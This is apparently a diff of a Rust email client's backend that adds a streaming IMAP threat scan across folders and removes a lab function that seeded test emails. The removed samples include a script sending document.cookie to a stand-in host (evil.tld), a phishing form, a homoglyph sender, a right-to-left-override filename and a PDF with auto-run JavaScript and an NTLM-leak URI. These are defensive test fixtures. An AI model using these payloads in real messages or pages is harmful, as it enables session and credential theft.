@@ -10,7 +10,7 @@ use core_crypto::MasterKey;
 use core_mailcow::{discover_mailcow_endpoints, run_live_diagnostics, MailcowApiClient};
 use core_mime::{html_to_plain_fallback, parse_email_bounded, preview_safe_document, sanitize_outgoing_html};
 use core_protocols::dav::{self, DavAuth, ParsedCalendarEvent, ParsedVCard};
-use core_protocols::imap::{self, FetchedRawMessage, ImapAuth, ImapStreamChunk};
+use core_protocols::imap::{self, FetchedRawMessage, ImapAuth, ImapStreamChunk, ThreatScanChunk};
 use core_protocols::oauth2::{
     self, OAuthProviderConfig, OAuthTokenBundle,
 };
@@ -20,9 +20,9 @@ use core_protocols::spam_report::{self, SpamReportConfig};
 use core_security::analyze_message;
 use core_security::attachments::{cdr_transcode_image, export_with_motw, inspect_attachment};
 use core_storage::{
-    split_name_and_email, AccountRecord, AccountSecretsInput, AddressBookRow, CalendarEventRow,
-    CalendarRow, ContactRow, ContactSuggestionRow, EncryptedStore, FolderRow, MailRuleRow,
-    MessageSummaryRow,
+    split_name_and_email, AccountRecord, AccountSecretsInput, AccountThreatRow, AddressBookRow,
+    CalendarEventRow, CalendarRow, ContactRow, ContactSuggestionRow, EncryptedStore, FolderRow,
+    MailRuleRow, MessageSummaryRow,
 };
 use serde::{Deserialize, Serialize};
 use std::collections::HashMap;
@@ -171,6 +171,83 @@ impl From<MessageSummaryRow> for MessageSummaryDto {
             threat_level: r.threat_level,
             rspamd_score: r.rspamd_score,
             e2ee_status: r.e2ee_status,
+        }
+    }
+}
+
+#[derive(Debug, Clone, Serialize, Deserialize)]
+pub struct AccountThreatHitDto {
+    pub message_id: String,
+    pub account_id: String,
+    pub folder_id: String,
+    pub folder_imap_name: String,
+    pub folder_display_name: String,
+    pub folder_role: String,
+    pub imap_uid: u32,
+    pub subject: String,
+    pub from_display: String,
+    pub from_address: String,
+    pub date_unix: i64,
+    pub snippet: String,
+    pub threat_level: String,
+    pub rspamd_score: Option<f64>,
+    pub has_attachments: bool,
+    pub finding_titles: Vec<String>,
+    pub is_deep_scanned: bool,
+}
+
+#[derive(Debug, Clone, Serialize, Deserialize)]
+pub struct ThreatScanEventDto {
+    pub event_kind: String, // "status" | "folder" | "progress" | "hit" | "done" | "error"
+    pub status_text: Option<String>,
+    pub current_folder: Option<String>,
+    pub folders_done: u32,
+    pub folders_total: u32,
+    pub scanned_count: u32,
+    pub total_discovered: u32,
+    pub critical_count: u32,
+    pub high_count: u32,
+    pub medium_count: u32,
+    pub safe_low_count: u32,
+    pub hit: Option<AccountThreatHitDto>,
+}
+
+fn extract_finding_titles(security_report_json: &str) -> Vec<String> {
+    let Ok(val) = serde_json::from_str::<serde_json::Value>(security_report_json) else {
+        return Vec::new();
+    };
+    val.get("findings")
+        .and_then(|v| v.as_array())
+        .map(|arr| {
+            arr.iter()
+                .filter_map(|f| f.get("title").and_then(|t| t.as_str()).map(str::to_owned))
+                .take(4)
+                .collect()
+        })
+        .unwrap_or_default()
+}
+
+impl From<AccountThreatRow> for AccountThreatHitDto {
+    fn from(r: AccountThreatRow) -> Self {
+        let finding_titles = extract_finding_titles(&r.security_report_json);
+        Self {
+            message_id: r.message_id,
+            account_id: r.account_id,
+            folder_id: r.folder_id,
+            folder_imap_name: r.folder_imap_name,
+            folder_display_name: r.folder_display_name,
+            folder_role: r.folder_role,
+            imap_uid: r.imap_uid,
+            subject: r.subject,
+            from_display: r.from_display,
+            from_address: r.from_address,
+            date_unix: r.date_unix,
+            snippet: r.snippet,
+            threat_level: r.threat_level,
+            rspamd_score: r.rspamd_score,
+            has_attachments: r.has_attachments,
+            finding_titles,
+            is_deep_scanned: r.has_raw_blob,
         }
     }
 }
@@ -1460,130 +1537,632 @@ pub async fn sync_account_folder(
     })
 }
 
-/// Seed neutral security-validation test emails through the real MIME/threat/SQLCipher pipeline
-/// (using neutral `example.com` sandbox addresses — never personal user emails).
-pub fn seed_security_threat_lab(account_id: String) -> Result<SyncOutcomeDto, String> {
+/// List already-detected threats (`critical`, `high`, `medium`) across all folders on `account_id`
+/// from encrypted SQLCipher storage (highest severity first, then newest first).
+pub fn list_account_threats(
+    account_id: String,
+    include_junk_and_trash: bool,
+    limit: u32,
+) -> Result<Vec<AccountThreatHitDto>, String> {
     let store = get_store()?;
-    let folder_id = format!("{account_id}:INBOX");
-    store
-        .upsert_folder(&folder_id, &account_id, "INBOX", "Inbox", "inbox", 3, 3)
+    let rows = store
+        .list_account_flagged_threats(&account_id, include_junk_and_trash, limit as usize)
         .map_err(|e| e.to_string())?;
-    store
-        .add_trusted_contact("ops@example.com", Some("Security Ops"), "manual")
-        .map_err(|e| e.to_string())?;
+    Ok(rows.into_iter().map(Into::into).collect())
+}
 
-    let samples: &[(u32, &[u8])] = &[
-        (
-            9001,
-            concat!(
-                "From: Security Ops <ops@example.com>\r\n",
-                "To: lab@example.com\r\n",
-                "Subject: MailMaster TLS 1.3 & SQLCipher 4 Verified\r\n",
-                "Date: Tue, 01 Dec 2026 14:15:00 -0500\r\n",
-                "Authentication-Results: mail.example.com; spf=pass; dkim=pass; dmarc=pass\r\n",
-                "X-Spamd-Result: default: False [-1.40 / 15.00]; R_DKIM_ALLOW(-0.20)[example.com]; DMARC_POLICY_ALLOW(-0.50)[example.com]; R_SPF_ALLOW(-0.20)\r\n",
-                "Content-Type: text/html; charset=utf-8\r\n\r\n",
-                "<h2>MailMaster Security Core Active</h2>",
-                "<p>Your encrypted SQLCipher 4 vault and <strong>Zero-WebView Safe AST</strong> renderer are active.</p>",
-                "<ul><li>IMAPS 993 TLS 1.3 &amp; OAuth2 PKCE ready</li><li>SMTPS 465 clean EHLO (IPv6/NAT64 safe)</li><li>Remote trackers &amp; hostile attachments quarantined</li></ul>"
-            ).as_bytes(),
-        ),
-        (
-            9002,
-            concat!(
-                "From: \"billing@example.com\" <alerts@\u{0435}xample.com>\r\n",
-                "Reply-To: collect@evil-harvest.tld\r\n",
-                "To: lab@example.com\r\n",
-                "Subject: URGENT: Wire Transfer \u{202E}fdp.exe Verification\r\n",
-                "Date: Tue, 01 Dec 2026 14:22:00 -0500\r\n",
-                "Authentication-Results: mail.example.com; spf=fail; dkim=fail; dmarc=fail\r\n",
-                "X-Spamd-Result: default: True [11.80 / 15.00]; DMARC_POLICY_REJECT(4.00); R_SPF_FAIL(3.00); FORGED_SENDER(2.50); PHISHING(2.30)\r\n",
-                "Content-Type: text/html; charset=utf-8\r\n\r\n",
-                "<html><body>",
-                "<script>fetch('https://evil.tld/exfil?c='+document.cookie)</script>",
-                "<form action='https://evil.tld/login'><input name='pw'/></form>",
-                "<p>Please review your account immediately at <a href='https://evil-phish.tld/login?utm_source=attack&fbclid=999'>https://mail.example.com/billing</a></p>",
-                "<img src='https://u99.ct.sendgrid.net/wf/open?id=secret' width='1' height='1' />",
-                "</body></html>"
-            ).as_bytes(),
-        ),
-        (
-            9003,
-            concat!(
-                "From: Vendor Billing <invoices@unknown-vendor.example>\r\n",
-                "To: lab@example.com\r\n",
-                "Subject: Overdue Statement #44821 (Hostile Attachment Test)\r\n",
-                "Date: Tue, 01 Dec 2026 14:30:00 -0500\r\n",
-                "Authentication-Results: mail.example.com; spf=pass; dkim=none; dmarc=none\r\n",
-                "MIME-Version: 1.0\r\n",
-                "Content-Type: multipart/mixed; boundary=\"BOUND42\"\r\n\r\n",
-                "--BOUND42\r\n",
-                "Content-Type: text/plain; charset=utf-8\r\n\r\n",
-                "Attached is your invoice PDF. Please open immediately.\r\n",
-                "--BOUND42\r\n",
-                "Content-Type: application/pdf; name=\"Statement_44821.pdf\"\r\n",
-                "Content-Disposition: attachment; filename=\"Statement_44821.pdf\"\r\n\r\n",
-                "%PDF-1.7\n1 0 obj << /OpenAction << /S /JavaScript /JS (app.alert('pwn')) >> /URI (file://192.0.2.99/ntlm) >> endobj\r\n",
-                "--BOUND42\r\n",
-                "Content-Type: application/octet-stream; name=\"Receipt.pdf.exe\"\r\n",
-                "Content-Disposition: attachment; filename=\"Receipt.pdf.exe\"\r\n",
-                "Content-Transfer-Encoding: base64\r\n\r\n",
-                "TVqQAABGQUtFX1BFX0hFQURFUg==\r\n",
-                "--BOUND42--\r\n"
-            ).as_bytes(),
-        ),
-    ];
+/// Stream a real full-account security threat scan across every selected IMAP folder on `account_id`.
+///
+/// - Phase 1: Re-analyzes already-cached encrypted `.eml` blobs locally (zero network cost).
+/// - Phase 2: Streams every remaining message on the IMAP server (`window_days == 0` = all time)
+///   through MailMaster's Rust MIME + security threat engine, persisting flagged threats into
+///   SQLCipher so they can be inspected, reported as spam, or deleted in 1 click without bloating
+///   local storage with safe historical mail.
+/// - Phase 3 (Smart Hybrid mode): Automatically deep-fetches full bodies + attachments for
+///   header-flagged hits to inspect deceptive links, HTML XSS/forms, and risky attachments.
+pub async fn stream_scan_account_threats(
+    account_id: String,
+    single_folder: Option<String>,
+    include_junk_and_trash: bool,
+    window_days: u32,
+    deep_body_scan: bool,
+    sink: StreamSink<ThreatScanEventDto>,
+) -> Result<(), String> {
+    let store = get_store()?;
+    let accounts = store.list_accounts().map_err(|e| e.to_string())?;
+    let acc = accounts
+        .into_iter()
+        .find(|a| a.id == account_id)
+        .ok_or_else(|| format!("Account not found: {account_id}"))?;
+    let (imap_auth, _) = resolve_imap_and_smtp_auth(&store, &acc).await?;
 
-    let protected_domains = vec!["example.com".to_owned()];
-    let mut high_risk = 0u32;
-    for (uid, raw) in samples {
-        let parsed = parse_email_bounded(raw).map_err(|e| e.to_string())?;
-        let from_addr = parsed.from.first().map(|a| a.address.as_str()).unwrap_or("");
-        let from_disp = parsed.from.first().map(|a| a.display_name.as_str()).unwrap_or(from_addr);
-        let known = store.is_known_contact(from_addr).unwrap_or(false);
-        let report = analyze_message(&parsed, Some("mail.example.com"), known, &protected_domains);
-        if report.overall_level >= core_security::ThreatLevel::High {
-            high_risk += 1;
+    let own_domain = acc
+        .email
+        .rsplit_once('@')
+        .map(|(_, d)| d.to_ascii_lowercase())
+        .unwrap_or_default();
+    let protected_domains = if own_domain.is_empty() {
+        vec![]
+    } else {
+        vec![own_domain]
+    };
+
+    let since_unix = if window_days > 0 {
+        Some(chrono::Utc::now().timestamp() - (window_days as i64 * 86_400))
+    } else {
+        None
+    };
+
+    let mut scanned_count = 0u32;
+    let mut total_discovered = 0u32;
+    let mut folders_done = 0u32;
+    let mut folders_total = 0u32;
+    let mut current_folder: Option<String> = None;
+    let mut critical_count = 0u32;
+    let mut high_count = 0u32;
+    let mut medium_count = 0u32;
+    let mut safe_low_count = 0u32;
+    let mut hit_levels: HashMap<String, String> = HashMap::new();
+    let mut skip_uids_by_folder: HashMap<String, std::collections::HashSet<u32>> = HashMap::new();
+    let mut pending_deep_uids: HashMap<String, (String, String, Vec<u32>)> = HashMap::new();
+
+    let mut record_level = |msg_id: &str,
+                            level: &str,
+                            crit: &mut u32,
+                            high: &mut u32,
+                            med: &mut u32,
+                            safe_low: &mut u32| {
+        if let Some(prev) = hit_levels.insert(msg_id.to_owned(), level.to_owned()) {
+            match prev.as_str() {
+                "critical" => *crit = crit.saturating_sub(1),
+                "high" => *high = high.saturating_sub(1),
+                "medium" => *med = med.saturating_sub(1),
+                _ => *safe_low = safe_low.saturating_sub(1),
+            }
         }
-        let raw_blob = store
-            .store_quarantine_blob("raw_eml", raw)
-            .ok()
-            .map(|m| m.blob_id);
-        let msg_id = format!("{account_id}:INBOX:{uid}");
-        store
-            .upsert_message(
-                &msg_id,
-                &account_id,
-                &folder_id,
-                *uid,
-                &parsed.subject,
-                from_disp,
-                from_addr,
-                parsed.reply_to.first().map(|a| a.address.as_str()),
-                &serde_json::to_string(&parsed.to).unwrap_or_else(|_| "[]".into()),
-                "[]",
-                parsed.date_unix,
-                &parsed.snippet,
-                &parsed.plain_text,
-                &serde_json::to_string(&parsed.safe_doc).unwrap_or_else(|_| "{}".into()),
-                raw_blob.as_deref(),
+        match level {
+            "critical" => *crit += 1,
+            "high" => *high += 1,
+            "medium" => *med += 1,
+            _ => *safe_low += 1,
+        }
+    };
+
+    // Phase 1: Re-scan already-cached encrypted raw `.eml` blobs locally (instant, full body + attachments).
+    let cached_blobs = store
+        .list_account_cached_raw_blobs(
+            &acc.id,
+            single_folder.as_deref(),
+            include_junk_and_trash,
+            since_unix,
+        )
+        .unwrap_or_default();
+    if !cached_blobs.is_empty() {
+        total_discovered += cached_blobs.len() as u32;
+        let _ = sink.add(ThreatScanEventDto {
+            event_kind: "status".into(),
+            status_text: Some(format!(
+                "Re-analyzing {} locally cached encrypted messages…",
+                cached_blobs.len()
+            )),
+            current_folder: Some("Local Vault".into()),
+            folders_done,
+            folders_total,
+            scanned_count,
+            total_discovered,
+            critical_count,
+            high_count,
+            medium_count,
+            safe_low_count,
+            hit: None,
+        });
+
+        for row in cached_blobs {
+            let Ok(raw_bytes) = store.read_quarantine_blob(&row.raw_eml_blob_id, "raw_eml") else {
+                continue;
+            };
+            let raw = FetchedRawMessage {
+                uid: row.imap_uid,
+                is_read: row.is_read,
+                is_flagged: row.is_starred,
+                internal_date_unix: if row.date_unix > 0 { Some(row.date_unix) } else { None },
+                raw_rfc822: raw_bytes.to_vec(),
+            };
+            let Ok(parsed) = parse_email_bounded(&raw.raw_rfc822) else {
+                continue;
+            };
+            let from_addr = parsed.from.first().map(|a| a.address.as_str()).unwrap_or("");
+            let known = store.is_known_contact(from_addr).unwrap_or(false);
+            let report = analyze_message(
+                &parsed,
+                acc.trusted_authserv_id.as_deref(),
+                known,
+                &protected_domains,
+            );
+            let lvl = report.overall_level.as_str().to_owned();
+            skip_uids_by_folder
+                .entry(row.folder_imap_name.clone())
+                .or_default()
+                .insert(row.imap_uid);
+            scanned_count += 1;
+            record_level(
+                &row.message_id,
+                &lvl,
+                &mut critical_count,
+                &mut high_count,
+                &mut medium_count,
+                &mut safe_low_count,
+            );
+
+            // Refresh stored threat metadata (preserving existing encrypted blob via store_raw_blob = false).
+            let _ = ingest_raw_message(
+                &store,
+                &acc,
+                &row.folder_imap_name,
+                &row.folder_id,
+                &protected_domains,
+                &raw,
                 false,
-                !parsed.attachments.is_empty(),
-                !parsed.safe_doc.blocked_remote_urls.is_empty(),
-                parsed.safe_doc.trackers.len() as i64,
-                report.overall_level.as_str(),
-                &serde_json::to_string(&report).unwrap_or_else(|_| "{}".into()),
-                report.rspamd.as_ref().map(|r| r.score),
-            )
-            .map_err(|e| e.to_string())?;
+            );
+
+            if report.overall_level >= core_security::ThreatLevel::Medium {
+                let from_disp = parsed
+                    .from
+                    .first()
+                    .map(|a| a.display_name.as_str())
+                    .filter(|s| !s.is_empty())
+                    .unwrap_or(from_addr)
+                    .to_owned();
+                let finding_titles: Vec<String> = report
+                    .findings
+                    .iter()
+                    .map(|f| f.title.clone())
+                    .take(4)
+                    .collect();
+                let hit = AccountThreatHitDto {
+                    message_id: row.message_id,
+                    account_id: acc.id.clone(),
+                    folder_id: row.folder_id,
+                    folder_imap_name: row.folder_imap_name,
+                    folder_display_name: row.folder_display_name,
+                    folder_role: row.folder_role,
+                    imap_uid: row.imap_uid,
+                    subject: parsed.subject,
+                    from_display: from_disp,
+                    from_address: from_addr.to_owned(),
+                    date_unix: row.date_unix,
+                    snippet: parsed.snippet,
+                    threat_level: lvl,
+                    rspamd_score: report.rspamd.as_ref().map(|r| r.score),
+                    has_attachments: !parsed.attachments.is_empty(),
+                    finding_titles,
+                    is_deep_scanned: true,
+                };
+                if sink
+                    .add(ThreatScanEventDto {
+                        event_kind: "hit".into(),
+                        status_text: None,
+                        current_folder: Some("Local Vault".into()),
+                        folders_done,
+                        folders_total,
+                        scanned_count,
+                        total_discovered,
+                        critical_count,
+                        high_count,
+                        medium_count,
+                        safe_low_count,
+                        hit: Some(hit),
+                    })
+                    .is_err()
+                {
+                    return Ok(());
+                }
+            }
+        }
     }
 
-    Ok(SyncOutcomeDto {
-        folders_synced: 1,
-        messages_synced: samples.len() as u32,
-        high_risk_flagged: high_risk,
-        inbox_folder_id: folder_id,
-    })
+    // Phase 2: Stream every remaining message across all selected IMAP folders on the server.
+    let (tx, mut rx) = tokio::sync::mpsc::channel(128);
+    let host_s = acc.imap_host.clone();
+    let port = acc.imap_port;
+    let user_s = acc.username.clone();
+    let imap_auth_p = imap_auth.clone();
+    let single_folder_p = single_folder.clone();
+    let pin_p = acc.pinned_spki_sha256.clone();
+
+    let producer = tokio::spawn(async move {
+        imap::stream_account_threat_scan(
+            &host_s,
+            port,
+            &user_s,
+            &imap_auth_p,
+            single_folder_p.as_deref(),
+            include_junk_and_trash,
+            window_days,
+            deep_body_scan,
+            skip_uids_by_folder,
+            pin_p,
+            tx,
+        )
+        .await
+    });
+
+    let mut cancelled = false;
+    while let Some(chunk) = rx.recv().await {
+        match chunk {
+            ThreatScanChunk::Status(text) => {
+                if sink
+                    .add(ThreatScanEventDto {
+                        event_kind: "status".into(),
+                        status_text: Some(text),
+                        current_folder: current_folder.clone(),
+                        folders_done,
+                        folders_total,
+                        scanned_count,
+                        total_discovered,
+                        critical_count,
+                        high_count,
+                        medium_count,
+                        safe_low_count,
+                        hit: None,
+                    })
+                    .is_err()
+                {
+                    cancelled = true;
+                    break;
+                }
+            }
+            ThreatScanChunk::Folders(folders) => {
+                let mut live_names = Vec::with_capacity(folders.len());
+                for f in &folders {
+                    let fid = format!("{}:{}", acc.id, f.imap_name);
+                    let _ = store.upsert_folder(
+                        &fid,
+                        &acc.id,
+                        &f.imap_name,
+                        &f.display_name,
+                        &f.role,
+                        0,
+                        0,
+                    );
+                    live_names.push(f.imap_name.clone());
+                }
+                let _ = store.prune_missing_folders(&acc.id, &live_names);
+            }
+            ThreatScanChunk::FolderStarted {
+                folder_name,
+                folder_display_name,
+                folder_role: _,
+                folder_index,
+                total_folders: tf,
+                total_messages,
+            } => {
+                folders_total = tf;
+                folders_done = folder_index.saturating_sub(1);
+                total_discovered += total_messages;
+                current_folder = Some(folder_display_name.clone());
+                if sink
+                    .add(ThreatScanEventDto {
+                        event_kind: "folder".into(),
+                        status_text: Some(format!(
+                            "Scanning {folder_display_name} ({folder_index}/{tf} — {total_messages} messages)…"
+                        )),
+                        current_folder: Some(folder_name),
+                        folders_done: folder_index,
+                        folders_total: tf,
+                        scanned_count,
+                        total_discovered,
+                        critical_count,
+                        high_count,
+                        medium_count,
+                        safe_low_count,
+                        hit: None,
+                    })
+                    .is_err()
+                {
+                    cancelled = true;
+                    break;
+                }
+            }
+            ThreatScanChunk::Message {
+                folder_name,
+                folder_display_name,
+                folder_role,
+                raw,
+                is_full_body,
+            } => {
+                let Ok(parsed) = parse_email_bounded(&raw.raw_rfc822) else {
+                    continue;
+                };
+                let from_addr = parsed.from.first().map(|a| a.address.as_str()).unwrap_or("");
+                let known = store.is_known_contact(from_addr).unwrap_or(false);
+                let report = analyze_message(
+                    &parsed,
+                    acc.trusted_authserv_id.as_deref(),
+                    known,
+                    &protected_domains,
+                );
+                let lvl = report.overall_level.as_str().to_owned();
+                let folder_id = format!("{}:{folder_name}", acc.id);
+                let msg_id = format!("{}:{folder_name}:{}", acc.id, raw.uid);
+                scanned_count += 1;
+                record_level(
+                    &msg_id,
+                    &lvl,
+                    &mut critical_count,
+                    &mut high_count,
+                    &mut medium_count,
+                    &mut safe_low_count,
+                );
+
+                if report.overall_level >= core_security::ThreatLevel::Medium {
+                    // Persist flagged message into SQLCipher so Inspect / Spam / Delete work immediately.
+                    if let Ok((summary, _)) = ingest_raw_message(
+                        &store,
+                        &acc,
+                        &folder_name,
+                        &folder_id,
+                        &protected_domains,
+                        &raw,
+                        is_full_body,
+                    ) {
+                        if !is_full_body && !deep_body_scan {
+                            let entry = pending_deep_uids
+                                .entry(folder_name.clone())
+                                .or_insert_with(|| {
+                                    (folder_display_name.clone(), folder_role.clone(), Vec::new())
+                                });
+                            if entry.2.len() < 50 {
+                                entry.2.push(raw.uid);
+                            }
+                        }
+                        let finding_titles: Vec<String> = report
+                            .findings
+                            .iter()
+                            .map(|f| f.title.clone())
+                            .take(4)
+                            .collect();
+                        let hit = AccountThreatHitDto {
+                            message_id: summary.id,
+                            account_id: acc.id.clone(),
+                            folder_id,
+                            folder_imap_name: folder_name,
+                            folder_display_name,
+                            folder_role,
+                            imap_uid: raw.uid,
+                            subject: summary.subject,
+                            from_display: summary.from_display,
+                            from_address: summary.from_address,
+                            date_unix: summary.date_unix,
+                            snippet: summary.snippet,
+                            threat_level: lvl,
+                            rspamd_score: summary.rspamd_score,
+                            has_attachments: summary.has_attachments,
+                            finding_titles,
+                            is_deep_scanned: is_full_body,
+                        };
+                        if sink
+                            .add(ThreatScanEventDto {
+                                event_kind: "hit".into(),
+                                status_text: None,
+                                current_folder: current_folder.clone(),
+                                folders_done,
+                                folders_total,
+                                scanned_count,
+                                total_discovered,
+                                critical_count,
+                                high_count,
+                                medium_count,
+                                safe_low_count,
+                                hit: Some(hit),
+                            })
+                            .is_err()
+                        {
+                            cancelled = true;
+                            break;
+                        }
+                    }
+                } else if scanned_count % 25 == 0 {
+                    if sink
+                        .add(ThreatScanEventDto {
+                            event_kind: "progress".into(),
+                            status_text: None,
+                            current_folder: current_folder.clone(),
+                            folders_done,
+                            folders_total,
+                            scanned_count,
+                            total_discovered,
+                            critical_count,
+                            high_count,
+                            medium_count,
+                            safe_low_count,
+                            hit: None,
+                        })
+                        .is_err()
+                    {
+                        cancelled = true;
+                        break;
+                    }
+                }
+            }
+        }
+    }
+
+    drop(rx);
+    if !cancelled {
+        match producer.await {
+            Ok(Ok(())) => {}
+            Ok(Err(e)) => {
+                let _ = sink.add(ThreatScanEventDto {
+                    event_kind: "error".into(),
+                    status_text: Some(e.clone()),
+                    current_folder,
+                    folders_done,
+                    folders_total,
+                    scanned_count,
+                    total_discovered,
+                    critical_count,
+                    high_count,
+                    medium_count,
+                    safe_low_count,
+                    hit: None,
+                });
+                return Err(e);
+            }
+            Err(e) => {
+                let msg = format!("Threat scan task panicked: {e}");
+                let _ = sink.add(ThreatScanEventDto {
+                    event_kind: "error".into(),
+                    status_text: Some(msg.clone()),
+                    current_folder,
+                    folders_done,
+                    folders_total,
+                    scanned_count,
+                    total_discovered,
+                    critical_count,
+                    high_count,
+                    medium_count,
+                    safe_low_count,
+                    hit: None,
+                });
+                return Err(msg);
+            }
+        }
+
+        // Phase 3 (Smart Hybrid): Deep-inspect full bodies + attachments for header-flagged hits.
+        if !deep_body_scan && !pending_deep_uids.is_empty() {
+            let total_deep: usize = pending_deep_uids.values().map(|v| v.2.len()).sum();
+            let _ = sink.add(ThreatScanEventDto {
+                event_kind: "status".into(),
+                status_text: Some(format!(
+                    "Deep-inspecting links & attachments on {total_deep} flagged messages…"
+                )),
+                current_folder: Some("Deep Inspection".into()),
+                folders_done: folders_total,
+                folders_total,
+                scanned_count,
+                total_discovered,
+                critical_count,
+                high_count,
+                medium_count,
+                safe_low_count,
+                hit: None,
+            });
+
+            for (folder_name, (folder_display_name, folder_role, uids)) in pending_deep_uids {
+                let Ok(full_msgs) = imap::fetch_full_messages_by_uids(
+                    &acc.imap_host,
+                    acc.imap_port,
+                    &acc.username,
+                    &imap_auth,
+                    &folder_name,
+                    &uids,
+                    acc.pinned_spki_sha256.clone(),
+                )
+                .await
+                else {
+                    continue;
+                };
+                let folder_id = format!("{}:{folder_name}", acc.id);
+                for raw in full_msgs {
+                    let Ok(parsed) = parse_email_bounded(&raw.raw_rfc822) else {
+                        continue;
+                    };
+                    let from_addr = parsed.from.first().map(|a| a.address.as_str()).unwrap_or("");
+                    let known = store.is_known_contact(from_addr).unwrap_or(false);
+                    let report = analyze_message(
+                        &parsed,
+                        acc.trusted_authserv_id.as_deref(),
+                        known,
+                        &protected_domains,
+                    );
+                    let lvl = report.overall_level.as_str().to_owned();
+                    let Ok((summary, _)) = ingest_raw_message(
+                        &store,
+                        &acc,
+                        &folder_name,
+                        &folder_id,
+                        &protected_domains,
+                        &raw,
+                        true,
+                    ) else {
+                        continue;
+                    };
+                    record_level(
+                        &summary.id,
+                        &lvl,
+                        &mut critical_count,
+                        &mut high_count,
+                        &mut medium_count,
+                        &mut safe_low_count,
+                    );
+                    let finding_titles: Vec<String> = report
+                        .findings
+                        .iter()
+                        .map(|f| f.title.clone())
+                        .take(4)
+                        .collect();
+                    let hit = AccountThreatHitDto {
+                        message_id: summary.id,
+                        account_id: acc.id.clone(),
+                        folder_id: folder_id.clone(),
+                        folder_imap_name: folder_name.clone(),
+                        folder_display_name: folder_display_name.clone(),
+                        folder_role: folder_role.clone(),
+                        imap_uid: raw.uid,
+                        subject: summary.subject,
+                        from_display: summary.from_display,
+                        from_address: summary.from_address,
+                        date_unix: summary.date_unix,
+                        snippet: summary.snippet,
+                        threat_level: lvl,
+                        rspamd_score: summary.rspamd_score,
+                        has_attachments: summary.has_attachments,
+                        finding_titles,
+                        is_deep_scanned: true,
+                    };
+                    if sink
+                        .add(ThreatScanEventDto {
+                            event_kind: "hit".into(),
+                            status_text: None,
+                            current_folder: Some(folder_display_name.clone()),
+                            folders_done: folders_total,
+                            folders_total,
+                            scanned_count,
+                            total_discovered,
+                            critical_count,
+                            high_count,
+                            medium_count,
+                            safe_low_count,
+                            hit: Some(hit),
+                        })
+                        .is_err()
+                    {
+                        return Ok(());
+                    }
+                }
+            }
+        }
+
+        let _ = sink.add(ThreatScanEventDto {
+            event_kind: "done".into(),
+            status_text: Some(format!(
+                "Scanned {scanned_count} messages across {folders_total} folder(s): {critical_count} critical, {high_count} high, {medium_count} medium"
+            )),
+            current_folder: None,
+            folders_done: folders_total,
+            folders_total,
+            scanned_count,
+            total_discovered,
+            critical_count,
+            high_count,
+            medium_count,
+            safe_low_count,
+            hit: None,
+        });
+    }
+
+    Ok(())
 }
 
 pub fn list_folder_messages(folder_id: String, limit: u32) -> Result<Vec<MessageSummaryDto>, String> {
